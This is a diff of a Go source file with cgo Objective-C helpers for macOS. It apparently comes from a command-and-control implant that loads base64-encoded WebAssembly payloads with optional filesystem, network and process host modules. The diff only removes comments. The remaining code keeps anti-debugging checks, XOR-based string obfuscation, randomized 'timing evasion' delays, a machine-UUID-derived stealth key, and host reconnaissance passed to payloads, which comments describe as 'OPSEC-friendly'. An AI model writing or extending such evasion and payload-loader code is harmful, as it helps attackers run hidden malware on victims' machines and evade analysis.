@@ -38,7 +38,6 @@ import (
 #import <mach/mach.h>
 #import <unistd.h>
 
-// [1] ANTI-DEBUGGING
 static int check_debugger(void) {
     int mib[4];
     struct kinfo_proc info;
@@ -55,7 +54,6 @@ static int check_debugger(void) {
     return 0;
 }
 
-// Get system UUID
 static char* get_system_id(void) {
     io_service_t platformExpert = IOServiceGetMatchingService(kIOMainPortDefault,
         IOServiceMatching("IOPlatformExpertDevice"));
@@ -82,7 +80,7 @@ const (
 	wasmRunTimeout = 60 * time.Second
 )
 
-// Capability flags
+
 type WASMCapabilities struct {
 	AllowFileSystem bool `json:"allow_filesystem"`
 	AllowNetwork    bool `json:"allow_network"`
@@ -101,7 +99,7 @@ func DefaultCapabilities() WASMCapabilities {
 	}
 }
 
-// limitedBuffer
+
 type limitedBuffer struct {
 	buf       bytes.Buffer
 	limit     int
@@ -135,7 +133,7 @@ func (w *limitedBuffer) String() string {
 	return out
 }
 
-// Stealth state
+
 var (
 	stealthKey      []byte
 	stealthKeyOnce  sync.Once
@@ -144,15 +142,15 @@ var (
 	xorKey          = byte(0x42)
 )
 
-// Initialize stealth features
+
 func initStealth() {
 	stealthInitOnce.Do(func() {
-		// [1] Anti-debugging check
+
 		if C.check_debugger() == 1 {
 			debuggerFound = true
 		}
 
-		// Get machine ID for encryption
+
 		machineID := ""
 		if uuid := C.get_system_id(); uuid != nil {
 			defer C.free(unsafe.Pointer(uuid))
@@ -168,7 +166,7 @@ func initStealth() {
 	})
 }
 
-// [3] String obfuscation
+
 func obfuscateString(s string) string {
 	data := []byte(s)
 	obfuscated := make([]byte, len(data))
@@ -178,7 +176,7 @@ func obfuscateString(s string) string {
 	return base64.StdEncoding.EncodeToString(obfuscated)
 }
 
-// [6] Timing evasion
+
 func randomDelay(min, max time.Duration) time.Duration {
 	if min >= max {
 		return min
@@ -188,23 +186,23 @@ func randomDelay(min, max time.Duration) time.Duration {
 	return min + time.Duration(n.Int64())
 }
 
-// runWASMModule with stealth
+
 func runWASMModule(moduleB64 string, args []string) (string, error) {
-	// Initialize stealth
+
 	initStealth()
 
-	// [1] Check debugger
+
 	if debuggerFound {
 		return "", fmt.Errorf("debugger detected")
 	}
 
-	// [6] Timing evasion
+
 	time.Sleep(randomDelay(50*time.Millisecond, 300*time.Millisecond))
 
 	return runWASMModuleWithCapabilities(moduleB64, args, DefaultCapabilities())
 }
 
-// runWASMModuleWithCapabilities with stealth
+
 func runWASMModuleWithCapabilities(moduleB64 string, args []string, caps WASMCapabilities) (string, error) {
 	wasmBytes, err := base64.StdEncoding.DecodeString(moduleB64)
 	if err != nil {
@@ -234,7 +232,7 @@ func runWASMModuleWithCapabilities(moduleB64 string, args []string, caps WASMCap
 
 	wasi_snapshot_preview1.MustInstantiate(ctx, r)
 
-	// Register host modules
+
 	if caps.AllowFileSystem {
 		registerFileSystemModule(ctx, r)
 	}
@@ -256,20 +254,20 @@ func runWASMModuleWithCapabilities(moduleB64 string, args []string, caps WASMCap
 		WithStderr(out).
 		WithStdin(strings.NewReader(""))
 
-	// Set standard environment variables (OPSEC-friendly)
-	// These look like normal macOS/Unix environment variables
-	config = config.
-		WithEnv("HOSTNAME", meta.Hostname).      // Standard Unix
-		WithEnv("USER", meta.Username).          // Standard Unix
-		WithEnv("UID", meta.UID).                // Standard Unix
-		WithEnv("GID", meta.GID).                // Standard Unix
-		WithEnv("OS", meta.OS).                  // Standard
-		WithEnv("ARCH", meta.Arch).              // Standard
-		WithEnv("PID", meta.PID).                // Standard
-		WithEnv("PWD", meta.CWD).                // Standard Unix
-		WithEnv("GO_VERSION", runtime.Version()) // Go-specific
 
-	// Optionally add all environment variables
+
+	config = config.
+		WithEnv("HOSTNAME", meta.Hostname).
+		WithEnv("USER", meta.Username).
+		WithEnv("UID", meta.UID).
+		WithEnv("GID", meta.GID).
+		WithEnv("OS", meta.OS).
+		WithEnv("ARCH", meta.Arch).
+		WithEnv("PID", meta.PID).
+		WithEnv("PWD", meta.CWD).
+		WithEnv("GO_VERSION", runtime.Version())
+
+
 	if caps.AllowAllEnv {
 		for _, env := range os.Environ() {
 			parts := strings.SplitN(env, "=", 2)
@@ -279,7 +277,7 @@ func runWASMModuleWithCapabilities(moduleB64 string, args []string, caps WASMCap
 		}
 	}
 
-	// File system preopens if allowed
+
 	if caps.AllowFileSystem {
 		fsConfig := wazero.NewFSConfig().
 			WithDirMount(".", ".").
@@ -307,7 +305,7 @@ func runWASMModuleWithCapabilities(moduleB64 string, args []string, caps WASMCap
 	return strings.TrimRight(out.String(), "\n"), nil
 }
 
-// writeStringToMemory
+
 func writeStringToMemory(ctx context.Context, mod api.Module, s string) uint32 {
 	data := []byte(s)
 
@@ -332,7 +330,7 @@ func writeStringToMemory(ctx context.Context, mod api.Module, s string) uint32 {
 	return ptr
 }
 
-// readStringFromMemory
+
 func readStringFromMemory(mod api.Module, ptr, len uint32) string {
 	if ptr == 0 || len == 0 {
 		return ""
@@ -352,7 +350,7 @@ func readStringFromMemory(mod api.Module, ptr, len uint32) string {
 	return string(data)
 }
 
-// registerFileSystemModule
+
 func registerFileSystemModule(ctx context.Context, r wazero.Runtime) error {
 	builder := r.NewHostModuleBuilder("fs")
 
@@ -434,7 +432,7 @@ func registerFileSystemModule(ctx context.Context, r wazero.Runtime) error {
 	return err
 }
 
-// registerNetworkModule
+
 func registerNetworkModule(ctx context.Context, r wazero.Runtime) error {
 	builder := r.NewHostModuleBuilder("net")
 
@@ -460,7 +458,7 @@ func registerNetworkModule(ctx context.Context, r wazero.Runtime) error {
 	return err
 }
 
-// registerProcessModule
+
 func registerProcessModule(ctx context.Context, r wazero.Runtime) error {
 	builder := r.NewHostModuleBuilder("proc")
 
